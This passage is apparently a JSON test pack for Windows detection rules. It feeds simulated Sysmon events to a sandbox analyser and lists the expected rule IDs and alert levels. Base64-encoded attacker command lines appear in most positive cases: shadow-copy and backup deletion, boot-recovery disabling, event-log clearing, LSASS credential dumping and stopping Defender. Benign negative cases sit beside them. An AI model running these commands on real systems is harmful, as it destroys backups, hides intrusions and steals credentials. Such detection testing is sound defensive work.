@@ -1,0 +1,2738 @@
+{
+ "pack": "jt-win-attack",
+ "note": "Sysmon and Windows events sent as eventchannel XML into the sandbox analysisd (\"win\" cases). Attack command lines are in data_b64 so antivirus scanners do not quarantine this file.",
+ "sandbox_packs": [
+  "jt-portable-detect"
+ ],
+ "sandbox_lists": {
+  "jt-win-attack-encoded-parents": "\"C:\\Program Files\\Example RMM\\rmm-a.exe\":test\n\"C:\\\\Program Files\\\\Example RMM\\\\rmm-b.exe\":test\n"
+ },
+ "cases": [
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000001}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\vssadmin.exe",
+     "OriginalFileName": "vssadmin.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000002}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "dnNzYWRtaW4uZXhlIGRlbGV0ZSBzaGFkb3dzIC9hbGwgL3F1aWV0"
+    }
+   },
+   "expect_rule": "134001",
+   "note": "vssadmin removing every shadow copy",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000003}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\vssadmin.exe",
+     "OriginalFileName": "vssadmin.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000004}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "dnNzYWRtaW4gcmVzaXplIHNoYWRvd3N0b3JhZ2UgL2Zvcj1DOiAvb249QzogL21heHNpemU9NDAxTUI="
+    }
+   },
+   "expect_rule": "134001",
+   "note": "shadow storage shrunk to 401MB",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000005}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\vssadmin.exe",
+     "OriginalFileName": "vssadmin.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000006}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "vssadmin resize shadowstorage /for=C: /on=C: /maxsize=20GB"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: backup software sizing the storage"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000007}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\vssadmin.exe",
+     "OriginalFileName": "vssadmin.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000008}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "vssadmin list shadows"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: listing shadow copies"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000009}",
+     "ProcessId": "4242",
+     "Image": "C:\\Users\\Public\\v.exe",
+     "OriginalFileName": "VSSADMIN.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000010}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "di5leGUgZGVsZXRlIHNoYWRvd3MgL2FsbCAvcXVpZXQ="
+    }
+   },
+   "expect_rule": "134002",
+   "note": "renamed vssadmin",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000011}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wbem\\WMIC.exe",
+     "OriginalFileName": "WMIC.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000012}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "d21pYyBzaGFkb3djb3B5IGRlbGV0ZSAvbm9pbnRlcmFjdGl2ZQ=="
+    }
+   },
+   "expect_rule": "134003",
+   "note": "wmic shadowcopy delete",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000013}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000014}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtYyAiR2V0LVdtaU9iamVjdCBXaW4zMl9TaGFkb3dDb3B5IHwgRm9yRWFjaC1PYmplY3QgeyAkXy5EZWxldGUoKSB9Ig=="
+    }
+   },
+   "expect_rule": "134003",
+   "note": "PowerShell Win32_ShadowCopy Delete()",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000015}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000016}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "powershell -c \"Get-CimInstance Win32_ShadowCopy | Select-Object ID,InstallDate\""
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: listing shadow copies with PowerShell"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000017}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wbadmin.exe",
+     "OriginalFileName": "wbadmin.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000018}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "d2JhZG1pbiBkZWxldGUgY2F0YWxvZyAtcXVpZXQ="
+    }
+   },
+   "expect_rule": "134004",
+   "note": "wbadmin delete catalog",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000019}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wbadmin.exe",
+     "OriginalFileName": "wbadmin.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000020}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "wbadmin get versions"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: wbadmin get versions"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000021}",
+     "ProcessId": "4242",
+     "Image": "C:\\ProgramData\\w.exe",
+     "OriginalFileName": "WBADMIN.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000022}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "dy5leGUgZGVsZXRlIHN5c3RlbXN0YXRlYmFja3VwIC1rZWVwdmVyc2lvbnM6MA=="
+    }
+   },
+   "expect_rule": "134005",
+   "note": "renamed wbadmin",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000023}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\bcdedit.exe",
+     "OriginalFileName": "bcdedit.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000024}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "YmNkZWRpdCAvc2V0IHtkZWZhdWx0fSByZWNvdmVyeWVuYWJsZWQgTm8="
+    }
+   },
+   "expect_rule": "134006",
+   "note": "bcdedit recoveryenabled No",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000025}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\bcdedit.exe",
+     "OriginalFileName": "bcdedit.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000026}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "bcdedit /enum"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: bcdedit /enum"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000027}",
+     "ProcessId": "4242",
+     "Image": "C:\\ProgramData\\b.exe",
+     "OriginalFileName": "bcdedit.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000028}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "Yi5leGUgL3NldCB7ZGVmYXVsdH0gYm9vdHN0YXR1c3BvbGljeSBpZ25vcmVhbGxmYWlsdXJlcw=="
+    }
+   },
+   "expect_rule": "134007",
+   "note": "renamed bcdedit",
+   "expect_level": 13
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000029}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wevtutil.exe",
+     "OriginalFileName": "wevtutil.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000030}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "d2V2dHV0aWwuZXhlIGNsICJNaWNyb3NvZnQtV2luZG93cy1TeXNtb24vT3BlcmF0aW9uYWwi"
+    }
+   },
+   "expect_rule": "134010",
+   "note": "wevtutil cl Sysmon",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000031}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wevtutil.exe",
+     "OriginalFileName": "wevtutil.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000032}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "d2V2dHV0aWwgc2wgU2VjdXJpdHkgL2U6ZmFsc2U="
+    }
+   },
+   "expect_rule": "134010",
+   "note": "wevtutil disables a log",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000033}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\wevtutil.exe",
+     "OriginalFileName": "wevtutil.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000034}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "wevtutil qe System /c:5 /f:text"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: wevtutil query"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000035}",
+     "ProcessId": "4242",
+     "Image": "C:\\ProgramData\\e.exe",
+     "OriginalFileName": "wevtutil.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000036}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "ZS5leGUgY2xlYXItbG9nIFNlY3VyaXR5"
+    }
+   },
+   "expect_rule": "134011",
+   "note": "renamed wevtutil",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000037}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000038}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cG93ZXJzaGVsbCAtYyAiQ2xlYXItRXZlbnRMb2cgLUxvZ05hbWUgU2VjdXJpdHksU3lzdGVtIg=="
+    }
+   },
+   "expect_rule": "134012",
+   "note": "Clear-EventLog",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000039}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "OriginalFileName": "PowerShell.EXE",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000040}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "powershell -c \"Get-EventLog -LogName System -Newest 5\""
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: reading an event log"
+  },
+  {
+   "win": {
+    "channel": "System",
+    "provider": "Microsoft-Windows-Eventlog",
+    "level": "4",
+    "version": "0",
+    "task": "104",
+    "event_id": "104",
+    "data": {
+     "SubjectUserName": "bob",
+     "SubjectDomainName": "WIN-SANDBOX",
+     "Channel": "Microsoft-Windows-Sysmon/Operational"
+    }
+   },
+   "expect_rule": "134013",
+   "note": "System 104 log cleared (built-in 63104 was L5)",
+   "expect_level": 10
+  },
+  {
+   "win": {
+    "channel": "System",
+    "provider": "Microsoft-Windows-Eventlog",
+    "level": "4",
+    "version": "0",
+    "task": "104",
+    "event_id": "6005",
+    "data": {}
+   },
+   "expect_rule": "63105",
+   "note": "negative: event log service started stays at the built-in rule",
+   "expect_level": 5
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000041}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rundll32.exe",
+     "OriginalFileName": "rundll32.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000042}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cnVuZGxsMzIuZXhlIEM6XFdpbmRvd3NcU3lzdGVtMzJcY29tc3Zjcy5kbGwsIE1pbmlEdW1wIDYyNCBDOlxXaW5kb3dzXFRlbXBcbC5kbXAgZnVsbA=="
+    }
+   },
+   "expect_rule": "134015",
+   "note": "comsvcs MiniDump",
+   "expect_level": 14
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000043}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rundll32.exe",
+     "OriginalFileName": "rundll32.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000044}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cnVuZGxsMzIgY29tc3Zjcy5kbGwgIyswMDAwMDI0IDYyNCBDOlxXaW5kb3dzXFRlbXBcbC5kbXAgZnVsbA=="
+    }
+   },
+   "expect_rule": "134015",
+   "note": "comsvcs by ordinal",
+   "expect_level": 14
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000045}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rundll32.exe",
+     "OriginalFileName": "rundll32.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000046}",
+     "ParentImage": "C:\\Windows\\explorer.exe",
+     "ParentCommandLine": "\"C:\\Windows\\explorer.exe\"",
+     "CommandLine": "rundll32.exe C:\\Windows\\System32\\shell32.dll,Control_RunDLL desk.cpl"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: rundll32 of a System32 DLL"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000047}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Sysinternals\\procdump64.exe",
+     "OriginalFileName": "procdump",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000048}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cHJvY2R1bXA2NC5leGUgLWFjY2VwdGV1bGEgLW1hIGxzYXNzLmV4ZSBDOlxXaW5kb3dzXFRlbXBcby5kbXA="
+    }
+   },
+   "expect_rule": "134016",
+   "note": "procdump -ma lsass",
+   "expect_level": 14
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000049}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Sysinternals\\procdump64.exe",
+     "OriginalFileName": "procdump",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000050}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "procdump64.exe -accepteula -ma 4242 C:\\Windows\\Temp\\app.dmp"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: procdump of another process"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000051}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rdrleakdiag.exe",
+     "OriginalFileName": "rdrleakdiag.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000052}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "cmRybGVha2RpYWcuZXhlIC9wIDYyNCAvbyBDOlxXaW5kb3dzXFRlbXAgL2Z1bGxtZW1kbXAgL3dhaXQgMQ=="
+    }
+   },
+   "expect_rule": "134017",
+   "note": "rdrleakdiag fullmemdmp",
+   "expect_level": 14
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000053}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\rdrleakdiag.exe",
+     "OriginalFileName": "rdrleakdiag.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000054}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "rdrleakdiag.exe /?"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: rdrleakdiag help"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000055}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Microsoft SQL Server\\160\\Shared\\SqlDumper.exe",
+     "OriginalFileName": "SqlDumper.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000056}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "c3FsZHVtcGVyLmV4ZSA2MjQgMCAweDAxMTAw"
+    }
+   },
+   "expect_rule": "134018",
+   "note": "sqldumper full dump",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000057}",
+     "ProcessId": "4242",
+     "Image": "C:\\Program Files\\Microsoft SQL Server\\160\\Shared\\SqlDumper.exe",
+     "OriginalFileName": "SqlDumper.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000058}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\"",
+     "CommandLine": "sqldumper.exe 624 0 0x0120"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: sqldumper minidump"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "11",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000059}",
+     "ProcessId": "77",
+     "Image": "C:\\Windows\\System32\\Taskmgr.exe",
+     "TargetFilename": "C:\\Users\\user\\AppData\\Local\\Temp\\lsass.DMP",
+     "CreationUtcTime": "2026-12-10 00:00:00.000",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "134019",
+   "note": "lsass dump file",
+   "expect_level": 14
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "11",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000060}",
+     "ProcessId": "77",
+     "Image": "C:\\Windows\\System32\\WerFault.exe",
+     "TargetFilename": "C:\\Windows\\Temp\\nxlog.exe.4242.dmp",
+     "CreationUtcTime": "2026-12-10 00:00:00.000",
+     "User": "WIN-SANDBOX\\user"
+    }
+   },
+   "expect_rule": "none",
+   "note": "negative: WerFault crash dump of another program"
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000061}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\sc.exe",
+     "OriginalFileName": "sc.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
+     "ParentProcessGuid": "{f7867fdb-0000-0000-0000-000000000062}",
+     "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+     "ParentCommandLine": "\"C:\\Windows\\System32\\cmd.exe\""
+    },
+    "data_b64": {
+     "CommandLine": "IkM6XFdpbmRvd3Ncc3lzdGVtMzJcc2MuZXhlIiBzdG9wIFdpbkRlZmVuZA=="
+    }
+   },
+   "expect_rule": "134020",
+   "note": "sc stop WinDefend",
+   "expect_level": 12
+  },
+  {
+   "win": {
+    "sysmon": true,
+    "event_id": "1",
+    "data": {
+     "UtcTime": "2026-12-10 00:00:00.000",
+     "ProcessGuid": "{f7867fdb-0000-0000-0000-000000000063}",
+     "ProcessId": "4242",
+     "Image": "C:\\Windows\\System32\\sc.exe",
+     "OriginalFileName": "sc.exe",
+     "User": "WIN-SANDBOX\\user",
+     "IntegrityLevel": "High",
+     "Hashes": "SHA256=00",
